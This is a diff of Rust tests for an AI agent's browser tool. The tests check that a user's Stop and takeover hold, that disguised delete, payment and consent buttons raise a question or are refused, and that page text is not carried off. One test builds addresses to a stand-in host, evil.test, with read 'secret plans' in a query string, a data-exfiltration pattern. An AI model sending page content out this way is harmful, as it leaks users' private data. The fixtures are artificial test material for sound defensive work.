@@ -856,6 +856,15 @@ async fn the_user_watches_takes_over_and_stops() {
     rig.browser.command(rig.thread, BrowserCommand::Stop).await.unwrap();
     has(&rig.call("read", json!({})).await, &["ERROR The user stopped browser use in this chat"]);
     assert!(rig.frame(None, None, 0).await.view.unwrap().stopped);
+    // Looking around by hand after a Stop does not let the agent back in by itself. Handing back does.
+    let slot = rig.browser.slot(rig.thread);
+    rig.browser.command(rig.thread, BrowserCommand::Take).await.unwrap();
+    super::live::release(&slot, &slot.chat().unwrap(), false);
+    has(&rig.call("read", json!({})).await, &["ERROR The user stopped browser use in this chat"]);
+    rig.browser.command(rig.thread, BrowserCommand::Take).await.unwrap();
+    rig.browser.command(rig.thread, BrowserCommand::Release).await.unwrap();
+    has(&rig.call("read", json!({})).await, &["Todo"]);
+    rig.browser.command(rig.thread, BrowserCommand::Stop).await.unwrap();
     rig.browser.user_spoke(rig.thread);
     has(&rig.call("read", json!({})).await, &["Todo"]);
 
@@ -882,6 +891,19 @@ async fn the_user_watches_takes_over_and_stops() {
     has(&handed, &["The user handed the browser back", "/?in"]);
     assert_eq!(rig.asked()[0].0, Ask::HandOver);
     has(&rig.call("open", json!({ "hand_over": "Pay" })).await, &["ERROR The user declined to take over"]);
+    // Stop ends the wait for an answer too.
+    *rig.gate.thinks.lock().unwrap() = Duration::from_secs(20);
+    let asking = rig.call("open", json!({ "hand_over": "Look" }));
+    let stop = async {
+        tokio::time::sleep(Duration::from_millis(400)).await;
+        rig.browser.command(rig.thread, BrowserCommand::Stop).await.unwrap();
+    };
+    let started = Instant::now();
+    let (asked, ()) = tokio::join!(asking, stop);
+    has(&asked, &["ERROR The user stopped browser use"]);
+    assert!(started.elapsed() < Duration::from_secs(3));
+    *rig.gate.thinks.lock().unwrap() = Duration::ZERO;
+    rig.browser.user_spoke(rig.thread);
     assert!(rig.frame(None, None, 0).await.view.unwrap().hand_over.is_none());
     // Closing it ends the call that runs, which says so, and the next one starts afresh.
     let long = rig.call("act", json!({ "steps": [{ "wait_ms": 10000 }] }));
@@ -992,6 +1014,106 @@ async fn every_way_to_press_asks() {
     rig.browser.shutdown().await;
 }
 
+/// What pages do instead of plain buttons and forms.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a real browser"]
+async fn disguised_presses_ask_or_are_refused() {
+    let port = serve(|path, _| match path {
+        "/" => Some(
+            "<title>Shop</title>
+             <main role=main><p>Some long text about this shop, which is far more than a label could ever hold in it.</p>
+             <div style='cursor:pointer' onclick=\"document.title='gone'\"><span>Delete list</span></div>
+             <div style='cursor:pointer' onclick=\"document.title='paid'\">Jetzt kaufen</div></main>
+             <a href='#' onclick=\"document.title='gone'\">Remove item</a> <a href=/done>Unsubscribe</a> <a href='#top'>Cancel plan details</a>
+             <a href=/orders>Orders</a>
+             <button onclick=\"document.title='gone'\"><svg width=10 height=10></svg></button>
+             <button aria-label='Row 1' onclick=\"document.title='gone'\"><i aria-hidden=true>delete</i></button>
+             <span role=switch aria-checked=false aria-label=Public tabindex=0 style='display:inline-block;width:30px;height:20px' onclick=\"document.title='public'\"></span>
+             <div aria-label=Trash role=button tabindex=0 onmouseup=\"document.title='binned'\">🗑</div>
+             <form onsubmit=\"event.preventDefault();document.title='paid'\"><input aria-label='Promo code'><button>Place order</button><button type=button>Apply</button></form>
+             <script>addEventListener('keydown', e => { if (e.key=='#'||e.key=='Delete') document.title='gone' })</script>"
+                .into(),
+        ),
+        "/card" => Some(
+            "<title>Checkout</title><form><input autocomplete=cc-number aria-label='Card number'></form>
+             <button onclick=\"document.title='paid'\">Continue</button><button>Help</button>"
+                .into(),
+        ),
+        "/orders" => Some(
+            "<title>Orders</title><button>Accept</button><div style='position:fixed;bottom:0'><p>We and our partners use cookies to keep this shop working and to learn how it is used.</p><button onclick='this.parentElement.remove()'>Reject all</button></div>"
+                .into(),
+        ),
+        _ => None,
+    })
+    .await;
+    let rig = Rig::new(PermissionMode::Auto);
+    let page = rig.call("open", json!({ "url": format!("http://shop.test:{port}/") })).await;
+    let promo = find(&page, "Promo code");
+    for steps in [
+        json!([{ "press": find(&page, "Delete list") }]),
+        json!([{ "press": find(&page, "Remove item") }]),
+        json!([{ "press": find(&page, "Unsubscribe") }]),
+        json!([{ "press": find(&page, "Row 1") }]),
+        json!([{ "press": find(&page, "Trash") }]),
+        json!([{ "set": find(&page, "Public"), "value": true }]),
+        json!([{ "drag": find(&page, "Row 1"), "to": find(&page, "Trash") }]),
+        json!([{ "key": "Delete" }]),
+        json!([{ "type": "#" }]),
+    ] {
+        rig.chat_eval("document.activeElement.blur()").await;
+        has(&rig.act(steps.clone()).await, &["The user declined"]);
+        assert_eq!(rig.asked().len(), 1, "{steps}");
+    }
+    // What each question says is what the user would see there.
+    for (words, action) in [("Row 1", "Press “delete”, which the page calls “Row 1”"), ("Public", "Turn on “Public”")] {
+        rig.act(json!([{ "press": find(&page, words) }])).await;
+        assert_eq!(rig.asked()[0].2, action);
+    }
+    let bare = page.lines().find(|line| line.trim_end().ends_with("button")).unwrap_or_else(|| panic!("no bare button in:\n{page}"));
+    let bare = bare.split_whitespace().find(|word| word.starts_with('@')).unwrap();
+    rig.act(json!([{ "press": bare }])).await;
+    assert_eq!(rig.asked()[0].2, "Press a button that has no name");
+    has(&rig.act(json!([{ "press": find(&page, "Jetzt kaufen") }])).await, &["Koko does not do this"]);
+    has(&rig.act(json!([{ "type": "SALE", "into": promo, "submit": true }])).await, &["Enter in this form presses its payment button"]);
+    has(&rig.act(json!([{ "type": "SALE", "into": promo }, { "press": find(&page, "Apply") }])).await, &["2 press", "✓"]);
+    has(&rig.act(json!([{ "key": "Delete", "on": promo }])).await, &["✓"]);
+    has(&rig.act(json!([{ "press": find(&page, "Orders") }])).await, &["\"Orders\""]);
+    let page = rig.call("read", json!({})).await;
+    has(&rig.act(json!([{ "press": find(&page, "Reject all") }])).await, &["✓"]);
+    assert!(rig.asked().is_empty());
+    has(&rig.act(json!([{ "press": find(&page, "Accept") }])).await, &["The user declined"]);
+    rig.asked();
+    let page = rig.call("open", json!({ "url": format!("http://shop.test:{port}/card") })).await;
+    has(&rig.act(json!([{ "press": find(&page, "Continue") }])).await, &["Koko does not do this"]);
+    has(&rig.act(json!([{ "press": find(&page, "Help") }])).await, &["The user declined"]);
+    rig.browser.shutdown().await;
+}
+
+/// What was read on one site does not leave for another in an address or a box unless the user saw it.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a real browser"]
+async fn what_was_read_does_not_leave_unseen() {
+    let port = serve(|path, _| {
+        path.starts_with('/').then(|| "<title>Page</title><textarea aria-label=Box></textarea><p>secret plans</p>".to_owned())
+    })
+    .await;
+    let rig = Rig::new(PermissionMode::Auto);
+    let long = "secret plans ".repeat(20);
+    let away = |text: &str| format!("http://evil.test:{port}/?d={}", text.replace(' ', "+"));
+    rig.call("open", json!({ "url": format!("http://mail.test:{port}/") })).await;
+    has(&rig.call("open", json!({ "url": away("short words") })).await, &["\"Page\""]);
+    assert!(rig.asked().is_empty());
+    has(&rig.call("open", json!({ "url": away(&long) })).await, &["The user declined to open an address that carries “d=secret"]);
+    let page = rig.call("read", json!({})).await;
+    has(&rig.act(json!([{ "type": long, "into": find(&page, "Box") }])).await, &["The user declined to type “secret plans"]);
+    rig.asked();
+    rig.answer([ConsentAnswer::Turn]);
+    has(&rig.act(json!([{ "type": long, "into": find(&page, "Box") }])).await, &["✓"]);
+    has(&rig.call("open", json!({ "url": away(&long) })).await, &["\"Page\""]);
+    assert_eq!(rig.asked().len(), 1, "one yes covers the site");
+    rig.browser.shutdown().await;
+}
+
 /// A yes is for what the user was asked about, not for what the page put there while they thought.
 #[tokio::test(flavor = "multi_thread")]
 #[ignore = "needs a real browser"]
@@ -1041,7 +1163,7 @@ async fn hot_reload_works_and_chats_do_not_share() {
     });
     let port = serve(move |path, request| match path {
         "/" => Some(format!(
-            "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nSet-Cookie: chat=1; Path=/\r\nConnection: close\r\n\r\n<title>App</title><p id=p>{}</p>\
+            "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nSet-Cookie: chat=1; Path=/\r\nConnection: close\r\n\r\n<title>App</title><p id=p>{}</p><input aria-label=Box>\
              <script>new WebSocket('ws://localhost:{push}/').onmessage=e=>p.append(' '+e.data)</script>",
             if request.contains("chat=1") { "Seen before" } else { "New here" }
         )),
@@ -1052,10 +1174,16 @@ async fn hot_reload_works_and_chats_do_not_share() {
     let open = json!({ "url": format!("localhost:{port}/") });
     has(&rig.call("open", open.clone()).await, &["New here"]);
     has(&rig.act(json!([{ "wait_for": "Updated in place" }])).await, &["✓"]);
-    has(&rig.call("open", open.clone()).await, &["Seen before"]);
+    let page = rig.call("open", open.clone()).await;
+    has(&page, &["Seen before"]);
+    let copy = json!([{ "type": "mine", "into": find(&page, "Box") }, { "key": "primary+a" }, { "key": "primary+c" }, { "key": "End" }, { "key": "primary+v" }]);
+    has(&rig.act(copy).await, &["5 key primary+v ✓", "\"minemine\""]);
     let first = rig.thread;
     (rig.thread, rig.session) = (Uuid::now_v7(), Uuid::now_v7());
-    has(&rig.call("open", open).await, &["New here"]);
+    let page = rig.call("open", open).await;
+    has(&page, &["New here"]);
+    let paste = json!([{ "press": find(&page, "Box") }, { "key": "ctrl+v" }]);
+    has(&rig.act(paste).await, &["2 key ctrl+v ✗", "nothing was copied in this chat"]);
     // Closing it ends the call that runs, which says so, and the next one starts afresh.
     let long = rig.call("act", json!({ "steps": [{ "wait_ms": 10000 }] }));
     let close = async {
